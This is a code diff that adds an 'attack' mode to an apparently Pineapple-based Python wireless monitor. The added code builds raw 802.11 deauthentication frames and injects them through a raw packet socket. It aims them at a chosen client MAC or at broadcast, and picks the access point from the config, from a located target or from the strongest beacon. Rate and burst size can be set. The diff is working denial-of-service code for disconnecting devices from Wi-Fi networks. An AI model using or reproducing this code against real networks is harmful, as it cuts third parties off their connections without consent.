@@ -23,6 +23,7 @@ import os
 import re
 import select
 import signal
+import socket
 import struct
 import subprocess
 import time
@@ -41,6 +42,7 @@ LOG_LIMIT = 512 * 1024
 AP_LIMIT, AP_MAX_AGE = 200, 300
 CHANNELS = range(1, 14)                # 2.4 GHz only
 LISTEN_SECONDS = 1.5                   # listen time per channel while locating
+SURVEY_SECONDS = 3.0                   # listen time for beacons when picking an access point
 SETTLE_SECONDS = 6                     # wait for the radio after a channel change
 
 
@@ -146,11 +148,44 @@ class PcapReader(object):
             yield packet
 
 
+def deauth_frame(dst, src, bssid, reason=7, seq=0):
+    """A deauthentication management frame, ready for the monitor interface.
+    The driver injects it on the air and adds the radiotap header itself."""
+    return (struct.pack("<BB", 0xC0, 0x00) +         # type: management, subtype: deauth
+            b"\xff\xff" +                             # duration
+            bytes.fromhex(dst.replace(":", "")) +
+            bytes.fromhex(src.replace(":", "")) +
+            bytes.fromhex(bssid.replace(":", "")) +
+            struct.pack("<H", seq & 0xFFFF) +         # sequence number
+            struct.pack("<H", reason))                # reason code
+
+
+class Injector(object):
+    """Sends raw 802.11 frames on the monitor interface. A raw packet socket
+    bound to the interface is how aireplay-ng and mdk3 inject: the driver
+    puts the frame on the air."""
+
+    def __init__(self, interface):
+        self.interface = interface
+        self.socket = socket.socket(socket.AF_PACKET, socket.SOCK_RAW, socket.htons(3))
+        self.socket.bind((interface, 0))
+
+    def send(self, frame):
+        self.socket.send(frame)
+
+    def close(self):
+        try:
+            self.socket.close()
+        except socket.error:
+            pass
+
+
 class Monitor(object):
     def __init__(self):
         self.bssids, self.threshold = set(), 10
         self.mode, self.target = "scan", ""
         self.wanted_channel, self.target_ip = None, ""
+        self.target_mac, self.send_rate, self.burst, self.reason = "", 20, 0, 7
         self.signature, self.current_channel = None, None
         self.clear()
 
@@ -170,17 +205,29 @@ class Monitor(object):
         if channel is not None and not 1 <= channel <= 13:
             channel = None
         target_ip = str(config.get("target_ip", "")).strip()
-        signature = (config.get("mode"), target, channel, target_ip, config.get("nonce"))
+        target_mac = str(config.get("target_mac", "")).lower()
+        active = bool(target or channel or target_ip or target_mac)
+        mode = config.get("mode")
+        if not active:
+            mode = "scan"
+        elif mode != "attack":
+            mode = "watch"
+        signature = (mode, target, channel, target_ip, target_mac,
+                     config.get("burst"), config.get("rate"), config.get("nonce"))
         changed = signature != self.signature
         self.signature = signature
-        self.mode = "watch" if config.get("mode") == "watch" and (target or channel or target_ip) else "scan"
-        self.target = target if self.mode == "watch" else ""
-        self.wanted_channel = channel if self.mode == "watch" else None
-        self.target_ip = target_ip if self.mode == "watch" else ""
-        # A watch with no BSSID counts every access point on the channel.
-        self.bssids = set([self.target]) if self.target else (None if self.mode == "watch" else set())
+        self.mode = mode
+        self.target = target if mode != "scan" else ""
+        self.target_mac = target_mac if mode == "attack" else ""
+        self.wanted_channel = channel if mode != "scan" else None
+        self.target_ip = target_ip if mode != "scan" else ""
+        self.burst = max(0, min(1000000, int(config.get("burst", 0)))) if mode == "attack" else 0
+        self.send_rate = max(1, min(500, int(config.get("rate", 20))))
+        self.reason = max(0, min(65535, int(config.get("reason", 7))))
+        # A watch or attack with no BSSID counts every access point on the channel.
+        self.bssids = set([self.target]) if self.target else (None if mode != "scan" else set())
         self.threshold = max(1, min(1000, int(config.get("threshold", 10))))
-        if changed and self.mode == "watch":                # a new target starts a clean count
+        if changed and mode != "scan":                # a new target starts a clean count
             self.events.clear()
             self.alerts.clear()
             self.counts = {"deauth": 0, "disassoc": 0, "alert": 0}
@@ -252,6 +299,8 @@ class Monitor(object):
         return {"error": error, "seconds": int(now - self.started),
                 "mode": self.mode, "target": self.target, "channel": self.current_channel,
                 "scanning": self.mode == "scan",
+                "target_mac": self.target_mac, "burst": self.burst,
+                "send_rate": self.send_rate, "reason": self.reason,
                 "captured": self.captured, "received": self.received, "counts": self.counts,
                 "rate": self.rate(now),
                 "last_deauth": self.last_deauth,
@@ -364,6 +413,11 @@ class Radio(object):
         point, and no channel change is needed."""
         return run(["iw", "dev", AP_INTERFACE, "station", "get", address]) == 0
 
+    def bssid(self):
+        """The MAC address of the Pineapple's own access point."""
+        match = re.search(r"addr ([0-9a-f:]{17})", output(["iw", "dev", AP_INTERFACE, "info"]))
+        return match.group(1) if match else None
+
 
 class Capture(object):
     """tcpdump on the monitor interface. It can stop and start again, so a
@@ -418,7 +472,7 @@ class Session(object):
     change into a plan: resolve the target, find its channel, and restart
     the capture on that channel.
 
-    Phases: idle, scanning, watching, locating, restarting, failed.
+    Phases: idle, scanning, watching, attacking, locating, restarting, failed.
     """
 
     def __init__(self, monitor, radio, capture):
@@ -428,7 +482,9 @@ class Session(object):
         self.target = {}                    # ip, mac, bssid of the current target
         self.locate = None                  # {"channel", "tried", "total"}
         self.config_text, self.next_config = None, 0
-        self.locate_mac = None
+        self.locate_mac, self.found_bssid = None, None
+        self.injector, self.attack, self.sent = None, None, 0
+        self.attack_bssid, self.send_accum, self.last_tick = None, 0.0, None
 
     # ---- configuration ----
 
@@ -452,14 +508,17 @@ class Session(object):
         """Decide what to do after a config change. It only sets the phase;
         the next tick runs it, so the page can show the restarting phase."""
         self.error, self.locate, self.locate_mac = None, None, None
+        self.stop_attack()
+        self.attack, self.attack_bssid, self.found_bssid, self.sent = None, None, None, 0
         self.target = {"ip": self.monitor.target_ip or None,
-                       "mac": None, "bssid": self.monitor.target or None}
-        if self.monitor.mode != "watch":
+                       "mac": self.monitor.target_mac or None,
+                       "bssid": self.monitor.target or None}
+        if self.monitor.mode == "scan":
             self.wanted = None
             self.phase = "restarting"
             return
         wanted = self.monitor.wanted_channel
-        if self.monitor.target_ip and not self.monitor.target:
+        if self.monitor.target_ip and not self.monitor.target_mac:
             mac = resolve_target(self.monitor.target_ip)
             self.target["mac"] = mac
             if mac is None:
@@ -468,8 +527,11 @@ class Session(object):
                               "channel or the network instead" % self.monitor.target_ip)
                 self.phase = "failed"
                 return
+            self.monitor.target_mac = mac
             if self.radio.station(mac):
                 wanted = self.radio.channel()      # the client is on the Pineapple's own AP
+                if self.monitor.mode == "attack" and not self.monitor.target:
+                    self.attack_bssid = self.radio.bssid()
             else:
                 if not self.capture.start():
                     self.error = "the monitor interface did not start"
@@ -494,7 +556,76 @@ class Session(object):
             self.phase = "failed"
             return
         self.restarts += 1
-        self.phase = "watching" if self.monitor.mode == "watch" else "scanning"
+        if self.monitor.mode == "attack":
+            self.start_attack()
+        else:
+            self.phase = "watching" if self.monitor.mode == "watch" else "scanning"
+
+    # ---- the attack ----
+
+    def start_attack(self):
+        """Open the injector on the monitor interface and begin sending.
+        The access point comes from the config, from the located target, or
+        from the strongest beacon on the channel."""
+        bssid = self.attack_bssid or self.monitor.target
+        if not bssid:
+            bssid = self.find_access_point()
+        self.attack_bssid = bssid
+        if not bssid:
+            self.error = ("no access point was heard on channel %s. Select one "
+                          "from the scan, or enter its BSSID" % self.monitor.current_channel)
+            self.phase = "failed"
+            return
+        self.attack = {"dst": self.monitor.target_mac or BROADCAST,
+                       "src": bssid, "bssid": bssid, "started": time.time()}
+        self.sent, self.send_accum = 0, 0.0
+        try:
+            self.injector = Injector(INTERFACE)
+        except (socket.error, OSError) as problem:
+            self.error = "the injector did not start: %s" % problem
+            self.phase = "failed"
+            return
+        self.phase = "attacking"
+
+    def send_attack(self, seconds):
+        """Send the frames of this tick. A burst ends at its frame count and
+        the monitor keeps watching."""
+        self.send_accum += self.monitor.send_rate * seconds
+        count = int(self.send_accum)
+        self.send_accum -= count
+        for _ in range(count):
+            if self.monitor.burst and self.sent >= self.monitor.burst:
+                self.stop_attack()
+                self.phase = "watching"
+                return
+            frame = deauth_frame(self.attack["dst"], self.attack["src"],
+                                 self.attack["bssid"], self.monitor.reason, self.sent)
+            try:
+                self.injector.send(frame)
+            except (socket.error, OSError):
+                self.error = "the injector stopped sending"
+                self.stop_attack()
+                self.phase = "failed"
+                return
+            self.sent += 1
+
+    def stop_attack(self):
+        if self.injector is not None:
+            self.injector.close()
+            self.injector = None
+
+    def find_access_point(self):
+        """Listen for beacons on the current channel and return the BSSID of
+        the strongest access point, or None."""
+        best, level = None, -999
+        deadline = time.time() + SURVEY_SECONDS
+        while time.time() < deadline:
+            for packet in self.capture.packets(0.2):
+                frame = parse(packet)
+                if (frame and frame["kind"] == "beacon"
+                        and frame["signal"] is not None and frame["signal"] > level):
+                    best, level = frame["bssid"], frame["signal"]
+        return best
 
     def do_restart(self):
         """Move the radio to the wanted channel, then restart the capture."""
@@ -522,12 +653,15 @@ class Session(object):
                 if frame and (frame["src"] in wanted or frame["dst"] in wanted
                               or frame["bssid"] in wanted):
                     found = True
+                    self.found_bssid = frame["bssid"]
                     break
             if found:
                 break
         self.locate["tried"] += 1
         if found:
             self.wanted, self.phase = channel, "restarting"
+            if self.monitor.mode == "attack" and not self.monitor.target:
+                self.attack_bssid = self.found_bssid
             return
         if self.locate["tried"] >= self.locate["total"]:
             self.error = ("%s was not heard on any channel. It may be quiet, "
@@ -545,8 +679,12 @@ class Session(object):
             self.do_restart()
         elif before == "locating":
             self.do_locate_step()
+        seconds = 0.5 if self.last_tick is None else max(0.0, now - self.last_tick)
+        self.last_tick = now
         packets = []
         if self.capture.process is not None and self.phase not in ("restarting", "locating"):
+            if self.phase == "attacking":
+                self.send_attack(seconds)
             try:
                 packets = list(self.capture.packets(0.5))
             except RuntimeError as problem:
@@ -557,7 +695,8 @@ class Session(object):
     def state(self, now):
         state = self.monitor.state(now, self.error)
         state.update(phase=self.phase, wanted_channel=self.wanted,
-                     restarts=self.restarts, target=self.target, locate=self.locate)
+                     restarts=self.restarts, target=self.target, locate=self.locate,
+                     sent=self.sent, attack=self.attack)
         return state
 
 
